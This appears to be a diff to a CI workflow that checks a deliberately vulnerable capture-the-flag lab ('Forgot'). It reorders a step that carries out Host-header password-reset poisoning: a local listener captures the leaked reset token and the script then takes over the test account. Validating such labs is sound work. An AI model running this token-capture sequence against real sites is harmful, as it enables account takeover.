@@ -2,7 +2,7 @@ name: Forgot full target acceptance
 
 on:
   push:
-    branches: [lab/htb-forgot]
+    branches: [lab/htb-forgot, audit/main-labs-challenge-quality-20261214]
     paths:
       - ".github/workflows/forgot-build.yml"
       - ".github/workflows/forgot-checks.yml"
@@ -96,12 +96,38 @@ jobs:
           docker exec --user diego forgot-ci sh -c 'test "$(id -u)" != "0" && test ! -r /root/root.txt'
           docker exec --user diego forgot-ci sudo -n -l | grep -Fq "/opt/security/ml_security.py"
           docker exec --user diego forgot-ci sudo -n -l | grep -c "NOPASSWD:" | grep -qx "1"
+      - name: Verify Host-header reset visitor and external attacker callback
+        run: |
+          set -euo pipefail
+          host_gateway="$(docker network inspect bridge --format '{{(index .IPAM.Config 0).Gateway}}')"
+          test -n "$host_gateway"
+          reset_password="$(python3 -c 'import secrets; print(secrets.token_urlsafe(24))')"
+          echo "FORGOT_RESET_PASSWORD=$reset_password" >> "$GITHUB_ENV"
+          nohup python3 -m http.server 18081 --bind 0.0.0.0 --directory /tmp >/tmp/forgot-reset-callback.log 2>&1 &
+          callback_pid=$!
+          trap 'kill "$callback_pid" 2>/dev/null || true' EXIT
+          curl -fsS -H "Host: ${host_gateway}:18081" \
+            'http://127.0.0.1:18080/forgot?username=robert-dev-10090' >/tmp/forgot-reset-response
+          grep -q 'Password reset link has been sent' /tmp/forgot-reset-response
+          for attempt in $(seq 1 45); do
+            if grep -q 'GET /reset?token=' /tmp/forgot-reset-callback.log; then break; fi
+            sleep 1
+          done
+          grep -q 'GET /reset?token=' /tmp/forgot-reset-callback.log
+          reset_path="$(sed -n 's/.*"GET \(\/reset?token=[^ ]*\) HTTP\/.*/\1/p' /tmp/forgot-reset-callback.log | tail -n 1)"
+          test -n "$reset_path"
+          curl -fsS -H 'Host: forgot.trytopwn.test' -X POST \
+            --data-urlencode "password=$reset_password" \
+            --data-urlencode "confirm=$reset_password" \
+            "http://127.0.0.1:18080${reset_path}" | grep -q 'Password updated'
       - name: Verify authenticated ticket and escalation workflows
         run: |
           set -euo pipefail
           jar=/tmp/forgot-cookies.txt
+          test -n "${FORGOT_RESET_PASSWORD:-}"
           curl -fsS -c "$jar" -b "$jar" -H 'Host: forgot.trytopwn.test' \
-            -d 'username=robert-dev-10090&password=not-known-to-player' \
+            --data-urlencode 'username=robert-dev-10090' \
+            --data-urlencode "password=$FORGOT_RESET_PASSWORD" \
             -L http://127.0.0.1:18080/login -o /tmp/forgot-login.html
           grep -q 'Logged In As robert-dev-10090' /tmp/forgot-login.html
           curl -fsS -b "$jar" -H 'Host: forgot.trytopwn.test' \
@@ -197,28 +223,6 @@ jobs:
           grep -Fq "TTP_ROOT_FLAG_SHA256 $expected_root_sha" /tmp/forgot-root-review.log
           expected_root_flag="$(tr -d '\r\n' < labs/forgot/flags/root.txt)"
           grep -Fq "TTP_ROOT_FLAG_VALUE $expected_root_flag" /tmp/forgot-root-review.log
-      - name: Verify Host-header reset visitor and external attacker callback
-        run: |
-          set -euo pipefail
-          host_gateway="$(docker network inspect bridge --format '{{(index .IPAM.Config 0).Gateway}}')"
-          test -n "$host_gateway"
-          nohup python3 -m http.server 18081 --bind 0.0.0.0 --directory /tmp >/tmp/forgot-reset-callback.log 2>&1 &
-          callback_pid=$!
-          trap 'kill "$callback_pid" 2>/dev/null || true' EXIT
-          curl -fsS -H "Host: ${host_gateway}:18081" \
-            'http://127.0.0.1:18080/forgot?username=robert-dev-10090' >/tmp/forgot-reset-response
-          grep -q 'Password reset link has been sent' /tmp/forgot-reset-response
-          for attempt in $(seq 1 45); do
-            if grep -q 'GET /reset?token=' /tmp/forgot-reset-callback.log; then break; fi
-            sleep 1
-          done
-          grep -q 'GET /reset?token=' /tmp/forgot-reset-callback.log
-          reset_path="$(sed -n 's/.*"GET \(\/reset?token=[^ ]*\) HTTP\/.*/\1/p' /tmp/forgot-reset-callback.log | tail -n 1)"
-          test -n "$reset_path"
-          curl -fsS -H 'Host: forgot.trytopwn.test' -X POST \
-            --data-urlencode 'password=not-known-to-player' \
-            --data-urlencode 'confirm=not-known-to-player' \
-            "http://127.0.0.1:18080${reset_path}" | grep -q 'Password updated'
       - name: Verify vulnerable TensorFlow parser and ML gate
         run: |
           set -euo pipefail
